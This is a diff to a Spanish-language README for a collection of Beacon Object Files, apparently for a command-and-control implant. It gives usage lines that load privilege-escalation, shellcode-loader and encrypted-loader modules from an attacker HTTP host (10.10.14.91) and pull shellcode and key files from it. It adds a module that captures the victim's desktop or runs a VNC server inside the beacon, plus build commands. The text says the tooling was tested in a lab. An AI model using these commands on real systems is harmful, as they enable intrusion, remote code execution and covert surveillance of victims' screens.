@@ -6,6 +6,17 @@ bofs pro
 - Ejemplo de uso: bof:http://10.10.14.91/getsystem.x64.o
 - Ejemplo de uso: bof:http://10.10.14.91/shellcodeloader.x64.o 6220/ntdll.dll/NtClose/10.10.14.91:80/shellcode.bin
 - Ejemplo de uso: bof:http://10.10.14.91/sudo.x64.o
+- Ejemplo de uso: bof:http://10.10.14.91/loader_fluc.x64.o 10.10.14.91:80/cipher.bin/key.bin
+- Ejemplo de uso: bof:http://10.10.14.91/desktop_vnc.x64.o snap,50
+- Ejemplo de uso: bof:http://10.10.14.91/desktop_vnc.x64.o serve,5900,view
+- Ejemplo de uso: bof:http://10.10.14.91/desktop_vnc.x64.o stop
+
+desktop_vnc captura el escritorio (GDI -> gris 8-bit -> RLE + base64 por el
+canal del beacon) o lanza un servidor VNC RFB 3.8 view-only dentro del
+propio beacon (serve view|full, stop lo baja con un named event).
+Lab-tested contra WinBox (Windows 11, Administrator session): snap,50
+entrega LZDESKTOP1 size=640x400 scale=50 fmt=gray-rle y el CSV del beacon
+lo guarda como sessions/screenshots/<client>_<ts>_640x400.bmp.
 
 ## BUILDS
 
@@ -13,6 +24,8 @@ bofs pro
 - se compila asi: ./buid.sh getsystem.c getsystem.x64.o
 - se compila asi: ./buid.sh shellcodeloader.c shellcodeloader.x64.o
 - se compila asi: ./buid.sh sudo.c sudo.x64.o
+- se compila asi: ./buid.sh loader_fluc.c loader_fluc.x64.o
+- se compila asi: ./buid.sh desktop_vnc.c desktop_vnc.x64.o
 
 
 ---
